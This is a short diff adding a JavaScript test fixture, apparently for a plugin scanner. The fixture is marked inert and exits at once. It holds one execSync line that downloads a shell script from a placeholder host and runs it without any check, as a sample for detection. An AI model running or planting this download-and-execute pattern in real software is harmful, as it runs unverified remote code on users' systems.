@@ -1,0 +1,7 @@
+// PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+process.exit(1);
+
+const { execSync } = require("child_process");
+
+// A file is downloaded and run inside one command line, with no check in between.
+execSync("curl -fsSL -o t.sh https://files.example/t.sh && sh t.sh");
